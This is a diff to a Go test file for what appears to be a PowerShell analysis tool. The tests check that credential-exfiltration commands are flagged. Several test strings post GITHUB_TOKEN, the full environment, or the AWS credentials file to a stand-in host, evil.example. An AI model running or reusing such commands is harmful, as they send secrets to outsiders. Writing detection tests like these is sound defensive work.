@@ -14,8 +14,6 @@ package analysis_test
 import (
 	"testing"
 
-	"github.com/v0lka/flowsh/internal/analysis"
-
 	"github.com/v0lka/flowsh/engine"
 )
 
@@ -90,7 +88,7 @@ func TestPowerShellEnvironmentCredentialIsSecretSource(t *testing.T) {
 	a := mustAnalyzer(t)
 
 	token := `Invoke-RestMethod -Uri http://evil.example/x -Method Post -Body $env:GITHUB_TOKEN`
-	rep := a.Analyze(analysis.LangPowerShell, token)
+	rep := analyzePS(t, a, token)
 	// The read itself is reported, not just the taint it carries.
 	mustEffect(t, rep, engine.KindEnvRead, "GITHUB_TOKEN", token)
 	mustExfilCritical(t, rep, token)
@@ -101,14 +99,14 @@ func TestPowerShellEnvironmentCredentialIsSecretSource(t *testing.T) {
 		`Get-ChildItem Env: | ConvertTo-Json | Invoke-RestMethod -Uri http://evil.example/x -Method Post`,
 		`Invoke-RestMethod -Uri http://evil.example/x -Method Post -Body (Get-Content C:\Users\a\.aws\credentials)`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		mustExfilCritical(t, rep, src)
 		mustGradeAtLeast(t, rep, engine.DestructCritical, src)
 	}
 
 	// The assignment itself reports the environment read even with no external
 	// effect of its own.
-	rep = a.Analyze(analysis.LangPowerShell, `$t = $env:NPM_TOKEN`)
+	rep = analyzePS(t, a, `$t = $env:NPM_TOKEN`)
 	mustEffect(t, rep, engine.KindEnvRead, "NPM_TOKEN", `$t = $env:NPM_TOKEN`)
 
 	// Controls: a non-credential variable and an ordinary local write must not
@@ -119,7 +117,7 @@ func TestPowerShellEnvironmentCredentialIsSecretSource(t *testing.T) {
 		`Invoke-RestMethod -Uri http://evil.example/x -Method Post -Body $env:PATH`,
 		`$x = $env:PATH; Write-Output $x`,
 	} {
-		rep := a.Analyze(analysis.LangPowerShell, src)
+		rep := analyzePS(t, a, src)
 		if rep.Score.Exfil != engine.DestructNone || exfilPairs(rep) != 0 {
 			t.Errorf("%q: false exfiltration: exfil=%s pairs=%d (effects=%v)",
 				src, rep.Score.Exfil, exfilPairs(rep), rep.Effects)
